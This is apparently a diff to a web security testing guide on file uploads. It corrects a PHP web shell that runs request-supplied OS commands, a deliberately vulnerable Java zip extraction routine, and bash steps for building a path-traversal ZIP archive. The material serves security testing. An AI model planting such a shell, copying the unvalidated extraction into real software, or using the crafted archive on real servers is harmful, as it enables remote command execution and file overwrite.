@@ -49,7 +49,7 @@ The example below shows a simple PHP based shell, that executes operating system
 
 ```php
 <?php
-    if ($_SERVER['REMOTE_HOST'] === "FIXME") { // Set your IP address here
+    if ($_SERVER['REMOTE_ADDR'] === "FIXME") { // Set your IP address here
         if(isset($_REQUEST['cmd'])){
             $cmd = ($_REQUEST['cmd']);
             echo "<pre>\n";
@@ -107,31 +107,29 @@ A test against Archive Directory Traversal should include two parts:
 2. Logic that extracts compressed files either using custom code or a library. Archive Directory Traversal vulnerabilities exist when the extraction functionality doesn’t validate file paths in the archive. The example below shows a vulnerable implementation in Java:
 
 ```java
-Enumeration<ZipEntry> entries =​ ​zip​.g​etEntries();
+ZipFile zip = new ZipFile(uploadedFile);
+Enumeration<? extends ZipEntry> entries = zip.entries();
 
-while(entries​.h​asMoreElements()){
-    ZipEntry e ​= ​entries.nextElement();
+while (entries.hasMoreElements()) {
+    ZipEntry e = entries.nextElement();
     File f = new File(destinationDir, e.getName());
-    InputStream input = zip​.g​etInputStream(e);
-    IOUtils​.c​opy(input, write(f));
+    InputStream input = zip.getInputStream(e);
+    Files.copy(input, f.toPath());
 }
 ```
 
 Follow the steps below to create a ZIP file that can abuse the vulnerable code above once its uploaded to the web server:
 
 ```bash
-# Open a new terminal and create a tree structure
-# (more directory levels might be required based on the system being targeted)
-mkdir -p a/b/c
 # Create a base file
-echo 'base' > a/b/c/base
+echo 'base' > base
 # Create a traversed file
-echo 'traversed' > traversed
-# You can double check the tree structure using `tree` at this stage
-# Navigate to a/b/c root directory
-cd a/b/c
+echo 'traversed' > /tmp/traversed
 # Compress the files
-zip test.zip base ../../../traversed
+# (more directory levels might be required based on the system being targeted)
+zip test.zip base ../../../../../../../../tmp/traversed
+# Remove the local copy, so that it is not mistaken for the extracted file
+rm /tmp/traversed
 # Verify compressed files content
 unzip -l test.zip
 ```
